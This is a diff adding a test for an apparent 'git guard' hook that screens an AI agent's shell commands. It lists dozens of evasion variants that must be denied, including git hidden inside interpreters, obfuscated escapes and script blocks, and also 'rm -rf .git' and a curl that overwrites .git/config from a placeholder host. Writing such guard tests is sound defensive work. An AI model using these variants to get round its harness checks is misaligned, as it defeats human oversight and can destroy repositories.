@@ -926,3 +926,106 @@ test("git guard: SPB-147 review 6 — word boundaries, $[ ], (( ) ), <<<, commas
     assert.deepEqual(bad, []);
   } finally { w.done(); }
 });
+
+// SPB-147's seventh fresh-context review.
+test("git guard: SPB-147 review 7 — interpreter code, arithmetic, $'EOF', PowerShell blocks, case arms, \\U, rg --pre, .git and model files, paths into the checkout, scripts", () => {
+  const w = workspace();
+  try {
+    const app = w.app, ws = w.ws, A = bashPath(app);
+    const side = path.join(ws, "side");
+    fs.mkdirSync(side); git(side, "init", "-q", "-b", "main");
+    fs.writeFileSync(path.join(app, "s.sh"), "#!/bin/sh\ngit commit -am x\n");
+    fs.writeFileSync(path.join(ws, "build.sh"), "#!/bin/sh\necho building the git guard docs\n");
+    const cases = [
+      // an interpreter's code that names git
+      ["Bash", "app", `bash -c "{ git commit -am x; }"`],
+      ["Bash", "app", `bash -c "if true; then git commit -am x; fi"`],
+      ["Bash", "app", `bash -c 'for i in 1; do git commit -am x; done'`],
+      ["Bash", "app", `bash -c "env git commit -am x"`],
+      ["Bash", "app", `bash -c "X=1 git commit -am x"`],
+      ["Bash", "app", `bash -c "git prune"`],
+      ["Bash", "app", `bash -c "git filter-branch -f --tree-filter true HEAD"`],
+      ["Bash", "app", `sh -c "time git reset --hard"`],
+      ["PowerShell", "app", `cmd /c "call git commit -am x"`],
+      ["PowerShell", "app", `cmd /c "@git commit -am x"`],
+      ["PowerShell", "app", `cmd /c "if 1==1 git commit -am x"`],
+      ["PowerShell", "app", `cmd /c "g^it commit -am x"`],
+      ["PowerShell", "app", `powershell -c "if(1){git commit -am x}"`],
+      ["PowerShell", "app", `powershell -NoProfile -Command "{git commit -am x}.Invoke()"`],
+      ["Bash", "app", `python -c "import subprocess; subprocess.run(['git','commit','-am','x'])"`],
+      ["Bash", "app", `node -e "require('child_process').execFileSync('git',['commit','-am','x'])"`],
+      ["Bash", "app", `perl -e 'system("git","commit","-am","x")'`],
+      // $( ) inside arithmetic, and $(( … ) ) that is a subshell
+      ["Bash", "app", "echo $(( 1 + $(git commit -am x >/dev/null; echo 1) ))"],
+      ["Bash", "app", "echo \"$(( $(git commit -am x | wc -l) ))\""],
+      ["Bash", "app", "x=$(( $(git commit -am x | wc -l) )); echo $x"],
+      ["Bash", "app", "echo $(( a[$(git commit -am x)] ))"],
+      ["Bash", "app", "echo $((git commit -am x) )"],
+      // a here-document delimiter quoted $'EOF'
+      ["Bash", "app", "cat <<$'EOF'\nx\nEOF\ngit commit -am x\n$EOF"],
+      // PowerShell script blocks right after a word
+      ["PowerShell", "app", "1|%{git commit -am x}"],
+      ["PowerShell", "app", "1|?{git commit -am x}"],
+      ["PowerShell", "app", ".{git commit -am x}"],
+      ["PowerShell", "app", "1 | ForEach-Object -Process{git commit -am x}"],
+      ["PowerShell", "app", "Invoke-Command -ScriptBlock{git commit -am x}"],
+      ["PowerShell", "app", "switch(1){1{git commit -am x}}"],
+      // a case arm inside $( )
+      ["Bash", "app", "echo $(case a in a) git commit -am x;; esac)"],
+      ["Bash", "app", "echo \"$(case a in a) git commit -am x;; esac)\""],
+      // \U escapes, rg --pre
+      ["Bash", "app", "$'\\U00000067it' commit -am x"],
+      ["Bash", "app", "rg --pre git x stash"],
+      // other programs writing the checkout's .git or its model file alongside git
+      ["Bash", "app", "sed -i '$a [core]' .git/config && git status"],
+      ["Bash", "app", "perl -pi -e 's/x/y/' .git/config; git status"],
+      ["Bash", "app", "curl -so .git/config http://example.invalid/x && git status"],
+      ["Bash", "app", "ln -sf /tmp/evil .git/config; git status"],
+      ["Bash", "app", "tar -xf /tmp/x.tar -C .git; git status"],
+      ["Bash", "app", "rm -rf .git; git status"],
+      ["PowerShell", "app", "Invoke-WebRequest http://example.invalid/x -OutFile .git\\config; git status"],
+      ["PowerShell", "app", "Remove-Item -Recurse -Force .git; git status"],
+      ["PowerShell", "app", "git log | Out-File -FilePath:Demo.mpr"],
+      ["PowerShell", "app", "git log | Set-Content -Path:Demo.mpr"],
+      ["Bash", "app", "git log | sort -o Demo.mpr"],
+      ["Bash", "app", "git log | uniq - Demo.mpr"],
+      // git commands aimed at a path in the checkout
+      ["Bash", "ws", `git push '${A}' HEAD:refs/heads/injected`],
+      ["Bash", "ws", `git -C side push '${A}' HEAD:refs/heads/injected`],
+      ["Bash", "ws", `git receive-pack '${A}'`],
+      ["Bash", "ws", `git init '${A}'`],
+      ["Bash", "ws", `git clone side '${A}/sub'`],
+      ["Bash", "ws", `git -C side worktree add '${A}/wt'`],
+      ["Bash", "ws", `git -C side archive -o '${A}/Demo.mpr' HEAD`],
+      ["Bash", "ws", "git diff --output=app/Demo.mpr"],
+      // sourced scripts can change the folder; scripts written then run; a script file that runs git
+      ["Bash", "ws", ". ./f && git -C . commit -am x"],
+      ["PowerShell", "ws", ". C:\\tmp\\f.ps1; git commit -am x"],
+      ["Bash", "app", "cat > /tmp/s.sh <<'EOF'\ngit commit -am x\nEOF\nbash /tmp/s.sh"],
+      ["Bash", "app", "echo 'git commit -am x' > /tmp/s.sh; bash /tmp/s.sh"],
+      ["Bash", "app", "bash s.sh"],
+    ];
+    const wrong = [];
+    for (const [tool, where, command] of cases) {
+      const got = decide(tool, command, where === "app" ? app : ws, w.env);
+      if (got !== "deny") wrong.push(`${tool} (${where}): ${JSON.stringify(command)} -> ${got}`);
+    }
+    assert.deepEqual(wrong, []);
+    const fine = [
+      ["Bash", "app", "git log --format '%h' -3", "allow"],
+      ["Bash", "app", "git config get --all user.name", "allow"],
+      ["Bash", "ws", `node scripts/ticket.js new "git guard: refuse git push --force"`, "allow"],
+      ["Bash", "ws", `npm test -- --grep "git guard"`, "allow"],
+      ["Bash", "ws", "python scripts/git.py", "allow"],
+      ["Bash", "ws", "bash build.sh", "allow"],
+      ["Bash", "app", "git log -1 > \"$TEMP/last.txt\"", "allow"],
+      ["Bash", "app", "echo $(( 1 + 2 )); git status", "allow"],
+    ];
+    const bad = [];
+    for (const [tool, where, command, want] of fine) {
+      const got = decide(tool, command, where === "app" ? app : ws, w.env);
+      if (got !== want) bad.push(`${tool} (${where}): ${JSON.stringify(command)} -> ${got}, want ${want}`);
+    }
+    assert.deepEqual(bad, []);
+  } finally { w.done(); }
+});
